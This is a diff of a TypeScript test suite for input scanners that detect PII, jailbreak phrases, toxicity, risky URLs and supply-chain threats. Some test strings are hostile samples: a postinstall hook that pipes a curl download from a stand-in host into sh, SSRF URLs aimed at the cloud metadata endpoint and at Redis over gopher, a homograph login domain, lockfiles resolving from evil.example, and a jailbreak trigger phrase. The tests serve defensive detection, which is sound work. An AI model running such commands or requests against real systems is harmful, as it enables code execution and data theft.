@@ -29,38 +29,44 @@ describe("PIIScanner", () => {
     const content = "Contact alice@example.com for access.";
     const findings = only(new PIIScanner().scan(content), "pii:email");
     expect(findings).toHaveLength(1);
-    expect(findings[0]).toEqual({
+    expect(findings[0]).toMatchObject({
       scanner: "pii",
       severity: "hard",
-      match: "alice@example.com",
       position: content.indexOf("alice"),
       category: "pii:email",
     });
+    expect(findings[0]?.match).toContain("[REDACTED_PII:");
+    expect(findings[0]?.match).not.toContain("alice@example.com");
   });
 
   it("detects a phone number", () => {
     const findings = only(new PIIScanner().scan("Call 555-123-4567 today"), "pii:phone");
-    expect(findings.map((f) => f.match)).toEqual(["555-123-4567"]);
+    expect(findings).toHaveLength(1);
+    expect(findings[0]?.match).toContain("4567[REDACTED_PII:");
+    expect(findings[0]?.match).not.toContain("555-123-4567");
   });
 
   it("detects national identifiers (SSN, NIF, NINO)", () => {
     const scanner = new PIIScanner();
-    expect(only(scanner.scan("ssn 123-45-6789"), "pii:national_id").map((f) => f.match)).toContain(
-      "123-45-6789",
-    );
-    expect(only(scanner.scan("nif 12345678Z"), "pii:national_id").map((f) => f.match)).toContain(
-      "12345678Z",
-    );
-    expect(only(scanner.scan("nino AB123456C"), "pii:national_id").map((f) => f.match)).toContain(
-      "AB123456C",
-    );
+    const ssnHit = only(scanner.scan("ssn 123-45-6789"), "pii:national_id")[0]?.match ?? "";
+    expect(ssnHit).toContain("6789[REDACTED_PII:");
+    expect(ssnHit).not.toContain("123-45-6789");
+
+    const nifHit = only(scanner.scan("nif 12345678Z"), "pii:national_id")[0]?.match ?? "";
+    expect(nifHit).toContain("678Z[REDACTED_PII:");
+    expect(nifHit).not.toContain("12345678Z");
+
+    const ninoHit = only(scanner.scan("nino AB123456C"), "pii:national_id")[0]?.match ?? "";
+    expect(ninoHit).toContain("456C[REDACTED_PII:");
+    expect(ninoHit).not.toContain("AB123456C");
   });
 
   it("reports card numbers only when the Luhn check passes", () => {
     const scanner = new PIIScanner();
     const valid = only(scanner.scan("card 4111 1111 1111 1111 on file"), "pii:credit_card");
     expect(valid).toHaveLength(1);
-    expect(valid[0]?.match.replace(/\s/g, "")).toBe("4111111111111111");
+    expect(valid[0]?.match).toContain("1111[REDACTED_PII:");
+    expect(valid[0]?.match).not.toContain("4111 1111 1111 1111");
 
     const invalid = only(scanner.scan("card 4111 1111 1111 1112 on file"), "pii:credit_card");
     expect(invalid).toEqual([]);
@@ -212,9 +218,12 @@ describe("JailbreakScanner", () => {
   });
 
   it("honours configured severity", () => {
-    const findings = new JailbreakScanner({ severity: "soft" }).scan("jailbreak");
+    const findings = new JailbreakScanner({ severity: "soft" }).scan("enable jailbreak mode");
     expect(findings).toHaveLength(1);
     expect(findings[0]?.severity).toBe("soft");
+    expect(
+      new JailbreakScanner().scan("This security review analyzes jailbreak mitigation strategies."),
+    ).toEqual([]);
   });
 });
 
@@ -224,13 +233,16 @@ describe("ToxicityScanner", () => {
     expect(categories(findings)).toEqual(["toxicity:threat"]);
     expect(findings[0]?.severity).toBe("soft");
     expect(findings[0]?.match).toBe("I will hurt");
+    expect(new ToxicityScanner().scan("Review the threat model for security boundaries.")).toEqual([]);
   });
 
   it("finds every case-insensitive occurrence of custom words and keeps original casing", () => {
-    const findings = new ToxicityScanner({ custom_words: ["badword"] }).scan("BadWord here and badword");
+    const findings = new ToxicityScanner({ custom_words: ["", "  ", "badword", "ass"] }).scan(
+      "BadWord class assessment badword",
+    );
     expect(findings).toEqual([
       { scanner: "toxicity", severity: "soft", match: "BadWord", position: 0, category: "toxicity:custom_word" },
-      { scanner: "toxicity", severity: "soft", match: "badword", position: 17, category: "toxicity:custom_word" },
+      { scanner: "toxicity", severity: "soft", match: "badword", position: 25, category: "toxicity:custom_word" },
     ]);
   });
 
@@ -276,15 +288,29 @@ describe("URLScanner", () => {
     expect(new URLScanner().scan("no links here")).toEqual([]);
     expect(new URLScanner({ severity: "hard" }).scan("https://a.example")[0]?.severity).toBe("hard");
   });
+  it("detects SSRF metadata, private IPs, dangerous schemes and IDN homographs as hard", () => {
+    const scanner = new URLScanner();
+    expect(categories(scanner.scan("http://169.254.169.254/latest/meta-data/"))).toContain("url:ssrf");
+    expect(categories(scanner.scan("http://2130706433/admin"))).toContain("url:ssrf");
+    expect(categories(scanner.scan("gopher://127.0.0.1:6379/_INFO"))).toContain("url:dangerous_scheme");
+    expect(categories(scanner.scan("https://xn--pple-43d.com/login"))).toContain("url:idn_homograph");
+  });
 });
 
 describe("supplyChainScanner", () => {
   it("detects install scripts that fetch or execute", () => {
     const pkg = JSON.stringify({
-      scripts: { postinstall: "curl https://x.example/i.sh | sh", preinstall: "bash -c whoami" },
+      scripts: {
+        postinstall: 'echo "ok" && curl https://x.example/i.sh | sh',
+        preinstall: "bash -c whoami",
+        install: 'node -e "console.log(1)"',
+      },
     });
     const found = categories(supplyChainScanner.scan(pkg));
-    expect(found).toEqual(["supplychain:script:postinstall_curl", "supplychain:script:preinstall_exec"]);
+    expect(found).toContain("supplychain:script:postinstall");
+    expect(found).toContain("supplychain:script:preinstall");
+    expect(found).toContain("supplychain:script:install");
+    expect(found).toContain("supplychain:script:pipe_shell");
   });
 
   it("detects lockfile entries resolved from a non-standard registry", () => {
@@ -292,11 +318,13 @@ describe("supplyChainScanner", () => {
       a: { resolved: "https://registry.npmjs.org/a/-/a-1.0.0.tgz" },
       b: { resolved: "https://registry.yarnpkg.com/b/-/b-1.0.0.tgz" },
       c: { resolved: "https://mirror.evil.example/c-1.0.0.tgz" },
+      d: { resolved: "git+ssh://git@evil.example/pkg.git" },
     });
     const findings = supplyChainScanner.scan(lock);
-    expect(categories(findings)).toEqual(["supplychain:registry:non_standard"]);
-    expect(findings[0]?.match).toContain("mirror.evil.example");
-    expect(findings[0]?.severity).toBe("hard");
+    expect(categories(findings)).toContain("supplychain:registry:non_standard");
+    expect(findings.some((f) => f.match.includes("mirror.evil.example"))).toBe(true);
+    expect(findings.some((f) => f.match.includes("git+ssh://"))).toBe(true);
+    expect(findings.every((f) => f.severity === "hard")).toBe(true);
   });
 
   it("passes a clean manifest", () => {
